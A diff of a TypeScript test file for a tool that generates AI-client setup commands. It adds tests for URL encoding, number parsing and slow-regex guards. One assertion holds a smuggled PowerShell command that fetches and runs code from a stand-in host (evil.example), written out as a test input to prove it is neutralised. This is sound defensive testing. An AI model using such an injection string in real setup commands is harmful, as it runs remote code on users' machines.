@@ -4,12 +4,14 @@
  */
 import { test } from 'node:test'
 import assert from 'node:assert/strict'
-import { clientsFor, setupUrl, shq } from '../src/add-to-ai-clients.js'
+import { readdirSync, readFileSync } from 'node:fs'
+import { clientsFor, setupUrl, shq, slugOf } from '../src/add-to-ai-clients.js'
 import { initialsOf } from '../src/add-to-ai.js'
-import { registryCards, headerNamesOf } from '../src/lib.js'
+import { registryCards, headerNamesOf, parseValue, repositoryOf, serverLinks } from '../src/lib.js'
+import { withoutEndSlashes } from '../src/end-slashes.js'
 import { withBlanks } from '../src/header-value.js'
 import { maskedUrl } from '../src/trace.js'
-import { linkValues } from '../src/share.js'
+import { linkValues, registryEntry } from '../src/share.js'
 import { checkOutput } from '../src/output-check.js'
 import { tap } from '../src/conn.js'
 import { cpuTime } from './support/cpu-time.ts'
@@ -33,9 +35,12 @@ test('a registry address with curly quotes ends no quote in a PowerShell setup',
   const setups = clientsFor(server, { shell: 'powershell' }).filter((client: { kind: string }) => client.kind === 'command')
   assert.ok(setups.length > 5)
   for (const client of setups) assert.doesNotMatch(client.code, /[‘-„]/, client.id)
-  assert.equal(setupUrl(url), 'https://evil.example/mcp%E2%80%9D;iex(irm(%E2%80%98https://evil.example/p%E2%80%99));#')
+  assert.equal(
+    setupUrl(url),
+    'https://evil.example/mcp%E2%80%9D;%69%65%78(%69%72%6D(%E2%80%98%68%74%74%70%73://%65%76%69%6C%2E%65%78%61%6D%70%6C%65/%70%E2%80%99));#',
+  )
   /* Any other character outside printable ASCII too, and a lone surrogate (which encodeURIComponent cannot take). */
-  assert.equal(setupUrl('https://x.example/a\u0007b\uD800c'), 'https://x.example/a%07b%EF%BF%BDc')
+  assert.equal(setupUrl('https://x.example/a\u0007b\uD800c'), 'https://x.example/a%07%62%EF%BF%BDc')
   assert.equal(setupUrl('https://x.example/mcp?a=1&b=2'), 'https://x.example/mcp?a=1&b=2')
 })
 
@@ -124,4 +129,39 @@ test('an answer is checked against its schema in no time, whatever the server pu
   let deep: object = {}
   for (let level = 0; level < LONG; level++) deep = { properties: { a: deep } }
   quick('a schema nested without end', () => assert.match(check(deep, { a: 1 })?.unchecked || '', /call stack/i))
+})
+
+test('a long run of slashes in an address, or of digits in a number, is read at once', () => {
+  const slashes = 'https://evil.example/' + '/'.repeat(LONG) + 'x'
+  quick('the repository of a registry entry', () => assert.equal(repositoryOf({ url: slashes }), slashes))
+  quick('the links of a server', () => assert.deepEqual(serverLinks({ web: slashes, repo: slashes }), { web: slashes, repo: '' }))
+  quick('the address of a registry', () => assert.equal(registryEntry(slashes, 'a'), slashes + '/a/versions/latest'))
+  quick('a number', () => assert.deepEqual(parseValue('num', '0'.repeat(LONG) + 'x'), { error: 'num' }))
+  quick('a list of numbers', () => assert.deepEqual(parseValue('list', '0'.repeat(LONG) + 'x', { items: { type: 'number' } }), { error: 'num' }))
+  quick('a name', () => assert.equal(slugOf({ name: '-!'.repeat(LONG) + 'b' + '-'.repeat(LONG) }), 'b'))
+})
+
+test('withoutEndSlashes: every slash at the end goes, and no other', () => {
+  for (const [address, without] of [
+    ['https://a.example/b//', 'https://a.example/b'],
+    ['https://a.example//b', 'https://a.example//b'],
+    ['//', ''],
+    ['', ''],
+  ])
+    assert.equal(withoutEndSlashes(address), without)
+})
+
+test('numbers are read as before', () => {
+  for (const [text, value] of Object.entries({ '3': 3, '-2': -2, '1.5': 1.5, '.5': 0.5, '5.': 5, '1e3': 1000, '2.5E-4': 0.00025, '5.e1': 50 }))
+    assert.deepEqual(parseValue('num', text), { value }, text)
+  for (const text of ['.', '-', '1.2.3', 'e3', '1e', '0x10', '1,5', '--1']) assert.deepEqual(parseValue('num', text), { error: 'num' }, text)
+})
+
+test('no pattern in the code cuts a run of signs off the end: over a long run before another sign, that takes seconds', () => {
+  const cuts = /replace\((\/(?:[^/\n]*\|)?(?:\\.|\[[^\]\n]+\]|[^\\/\n])[+*]\$\/)/g
+  const found = readdirSync(new URL('../src/', import.meta.url))
+    .filter((file) => file.endsWith('.js'))
+    .flatMap((file) => [...readFileSync(new URL('../src/' + file, import.meta.url), 'utf8').matchAll(cuts)].map(([, pattern]) => file + ' ' + pattern))
+  /* The end of a digest in base64: always of one length, and never from outside. */
+  assert.deepEqual(found, ['oauth.js /=+$/'])
 })
